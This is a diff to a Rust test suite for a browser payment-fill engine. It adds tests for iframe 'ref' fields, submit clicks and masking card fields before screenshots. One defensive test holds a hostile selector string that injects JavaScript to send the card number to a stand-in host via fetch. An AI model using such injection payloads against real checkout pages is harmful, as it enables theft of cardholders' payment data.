@@ -25,7 +25,7 @@ use axum::http::StatusCode;
 use axum::response::{IntoResponse, Response};
 use axum::routing::{get, post};
 use axum::{Json, Router};
-use broker::{CamofoxPort, CardRecord, FieldKind, FieldSpec, FillRequest, PaymentId};
+use broker::{CamofoxPort, CardRecord, FieldKind, FieldSpec, FieldTarget, FillRequest, PaymentId};
 use camofox_client::client::CamofoxError;
 use camofox_client::{CamofoxClient, CamofoxConfig, CamofoxFillEngine, SettleConfig};
 use serde_json::{Value, json};
@@ -242,15 +242,15 @@ fn card() -> TestResult<CardRecord> {
 
 fn fields() -> Vec<FieldSpec> {
     vec![
-        FieldSpec {
+        FieldSpec::Selector {
             selector: "#card".to_string(),
             field_kind: FieldKind::CardNumber,
         },
-        FieldSpec {
+        FieldSpec::Selector {
             selector: "#expiry".to_string(),
             field_kind: FieldKind::Expiry,
         },
-        FieldSpec {
+        FieldSpec::Selector {
             selector: "#cvv".to_string(),
             field_kind: FieldKind::Cvv,
         },
@@ -362,7 +362,13 @@ async fn card_values_appear_only_in_type_bodies() -> TestResult<()> {
             card: &card,
         })
         .await?;
-    engine.click_submit(PaymentId::new(), TAB, "#pay").await?;
+    engine
+        .click_submit(
+            PaymentId::new(),
+            TAB,
+            &FieldTarget::Selector("#pay".to_string()),
+        )
+        .await?;
     engine.wait_for_settle(PaymentId::new(), TAB).await?;
     engine
         .capture_masked_result(PaymentId::new(), TAB, &fields())
@@ -451,7 +457,7 @@ async fn masked_capture_clears_fields_before_screenshot() -> TestResult<()> {
 async fn hostile_selector_cannot_escape_the_mask_expression() -> TestResult<()> {
     let fake = Arc::new(Fake::default());
     let (engine, _client) = engine(&start(Arc::clone(&fake)).await?)?;
-    let hostile = vec![FieldSpec {
+    let hostile = vec![FieldSpec::Selector {
         selector: "#card\"]);fetch('https://example.invalid/x?pan='+document.querySelector('#card').value);(//"
             .to_string(),
         field_kind: FieldKind::CardNumber,
@@ -631,5 +637,255 @@ async fn screenshot_failure_is_a_status_error() -> TestResult<()> {
     let (_engine, client) = engine(&start(Arc::clone(&fake)).await?)?;
 
     assert_eq!(client.screenshot(TAB).await, Err(CamofoxError::Status));
+    Ok(())
+}
+
+// ---------------------------------------------------------------------------
+// Ref-addressed fields: the provider-iframe path (ADR 0010)
+// ---------------------------------------------------------------------------
+
+/// Three ref-addressed fields, as an agent would report them after reading
+/// `textbox "Card number" [e1]` out of its aria snapshot.
+fn ref_fields() -> Vec<FieldSpec> {
+    vec![
+        FieldSpec::Ref {
+            r#ref: "e1".to_string(),
+            field_kind: FieldKind::CardNumber,
+        },
+        FieldSpec::Ref {
+            r#ref: "e2".to_string(),
+            field_kind: FieldKind::Expiry,
+        },
+        FieldSpec::Ref {
+            r#ref: "e3".to_string(),
+            field_kind: FieldKind::Cvv,
+        },
+    ]
+}
+
+/// One iframe field and one main-frame field: the mixed shape a real checkout
+/// can have (card fields in the provider frame, postcode on the page).
+fn mixed_fields() -> Vec<FieldSpec> {
+    vec![
+        FieldSpec::Ref {
+            r#ref: "e1".to_string(),
+            field_kind: FieldKind::CardNumber,
+        },
+        FieldSpec::Selector {
+            selector: "#postcode".to_string(),
+            field_kind: FieldKind::BillingPostcode,
+        },
+    ]
+}
+
+#[tokio::test]
+async fn ref_field_types_via_type_with_ref_key_and_never_evaluate() -> TestResult<()> {
+    let fake = Arc::new(Fake::default());
+    let (engine, _client) = engine(&start(Arc::clone(&fake)).await?)?;
+    let card = card()?;
+
+    engine
+        .fill_fields(FillRequest {
+            payment_id: PaymentId::new(),
+            tab_id: TAB,
+            fields: &ref_fields(),
+            card: &card,
+        })
+        .await?;
+
+    // Same primitive, same one-pass rule: three `/type` calls, no `evaluate`.
+    assert_eq!(
+        fake.count_route("POST /tabs/:id/type"),
+        3,
+        "one /type per ref field: {:?}",
+        fake.routes()
+    );
+    assert_eq!(
+        fake.count_route("POST /tabs/:id/evaluate"),
+        0,
+        "a ref fill still never uses evaluate (ADR 0005)"
+    );
+
+    let bodies: Vec<Value> = fake
+        .requests()
+        .into_iter()
+        .filter(|seen| seen.route() == "POST /tabs/:id/type")
+        .map(|seen| seen.body)
+        .collect();
+    assert_eq!(
+        bodies
+            .iter()
+            .map(|body| body["ref"].clone())
+            .collect::<Vec<_>>(),
+        vec![json!("e1"), json!("e2"), json!("e3")],
+        "each field is addressed by its ref, in order"
+    );
+    for body in &bodies {
+        assert!(
+            body.get("selector").is_none(),
+            "a ref field must not also send a selector: {body}"
+        );
+    }
+    Ok(())
+}
+
+#[tokio::test]
+async fn ref_submit_click_posts_ref_body() -> TestResult<()> {
+    let fake = Arc::new(Fake::default());
+    let (engine, _client) = engine(&start(Arc::clone(&fake)).await?)?;
+
+    engine
+        .click_submit(PaymentId::new(), TAB, &FieldTarget::Ref("e4".to_string()))
+        .await?;
+
+    let bodies: Vec<Value> = fake
+        .requests()
+        .into_iter()
+        .filter(|seen| seen.route() == "POST /tabs/:id/click")
+        .map(|seen| seen.body)
+        .collect();
+    assert_eq!(bodies.len(), 1, "the submit is clicked exactly once");
+    assert_eq!(bodies[0]["ref"], json!("e4"));
+    assert!(
+        bodies[0].get("selector").is_none(),
+        "the ref click must not carry a selector: {}",
+        bodies[0]
+    );
+    Ok(())
+}
+
+#[tokio::test]
+async fn selector_submit_click_still_posts_selector_body() -> TestResult<()> {
+    let fake = Arc::new(Fake::default());
+    let (engine, _client) = engine(&start(Arc::clone(&fake)).await?)?;
+
+    engine
+        .click_submit(
+            PaymentId::new(),
+            TAB,
+            &FieldTarget::Selector("#pay".to_string()),
+        )
+        .await?;
+
+    let body = fake
+        .requests()
+        .into_iter()
+        .find(|seen| seen.route() == "POST /tabs/:id/click")
+        .ok_or("no POST /tabs/:id/click")?
+        .body;
+    assert_eq!(body["selector"], json!("#pay"));
+    assert!(
+        body.get("ref").is_none(),
+        "a selector click must not carry a ref: {body}"
+    );
+    Ok(())
+}
+
+#[tokio::test]
+async fn masked_capture_types_placeholder_into_ref_fields_before_screenshot() -> TestResult<()> {
+    let fake = Arc::new(Fake::default());
+    let (engine, _client) = engine(&start(Arc::clone(&fake)).await?)?;
+    let fields = mixed_fields();
+
+    let png = engine
+        .capture_masked_result(PaymentId::new(), TAB, &fields)
+        .await?;
+    assert!(
+        png.starts_with(&[0x89, b'P', b'N', b'G']),
+        "PNG bytes returned"
+    );
+
+    let routes = fake.routes();
+    let mask_at = routes
+        .iter()
+        .position(|route| route == "POST /tabs/:id/evaluate")
+        .ok_or("no mask evaluate")?;
+    let shot_at = routes
+        .iter()
+        .position(|route| route == "GET /tabs/:id/screenshot")
+        .ok_or("no screenshot")?;
+    assert!(
+        mask_at < shot_at,
+        "the main-frame fields are cleared before the capture: {routes:?}"
+    );
+
+    // `evaluate` cannot cross into the frame, so it must only name the
+    // main-frame selector — never the ref.
+    let mask = fake
+        .requests()
+        .get(mask_at)
+        .and_then(|seen| seen.body.get("expression").cloned())
+        .unwrap_or(Value::Null)
+        .to_string();
+    assert!(
+        mask.contains("#postcode"),
+        "the evaluate clear names the selector field: {mask}"
+    );
+    assert!(
+        !mask.contains("e1"),
+        "the evaluate clear must not try to reach the iframe field: {mask}"
+    );
+
+    // The iframe field is masked with the fill primitive instead, before the
+    // screenshot, and the placeholder is not a card value.
+    let mask_type_at = routes
+        .iter()
+        .enumerate()
+        .filter(|(index, route)| **route == "POST /tabs/:id/type" && *index > mask_at)
+        .map(|(index, _)| index)
+        .next()
+        .ok_or("no /type mask for the ref field")?;
+    assert!(
+        mask_type_at < shot_at,
+        "the ref field is masked before the capture: {routes:?}"
+    );
+
+    let (target, placeholder) = fake
+        .requests()
+        .get(mask_type_at)
+        .map(|seen| {
+            (
+                seen.body.get("ref").cloned().unwrap_or(Value::Null),
+                seen.body
+                    .get("text")
+                    .and_then(Value::as_str)
+                    .unwrap_or_default()
+                    .to_string(),
+            )
+        })
+        .ok_or("no /type mask request")?;
+    assert_eq!(target, json!("e1"), "the mask targets the ref field");
+    assert!(
+        !placeholder.is_empty(),
+        "the mask overwrites the field with a non-empty placeholder"
+    );
+    assert!(
+        !placeholder.chars().any(|c| c.is_ascii_digit()),
+        "the placeholder is not card data: {placeholder:?}"
+    );
+    Ok(())
+}
+
+#[tokio::test]
+async fn ref_mask_failure_does_not_block_the_capture() -> TestResult<()> {
+    let fake = Arc::new(Fake::default());
+    // Fail every `/type`: after a submit the provider has usually replaced its
+    // form, so a ref mask that cannot land must not stop the screenshot.
+    fake.set_fail_type_index(Some(0));
+    let (engine, _client) = engine(&start(Arc::clone(&fake)).await?)?;
+
+    let outcome = engine
+        .capture_masked_result(PaymentId::new(), TAB, &ref_fields())
+        .await;
+
+    assert!(
+        outcome.is_ok(),
+        "a failed ref mask is tolerated; the evaluate clear stays mandatory"
+    );
+    assert_eq!(
+        fake.count_route("GET /tabs/:id/screenshot"),
+        1,
+        "the capture still happens"
+    );
     Ok(())
 }
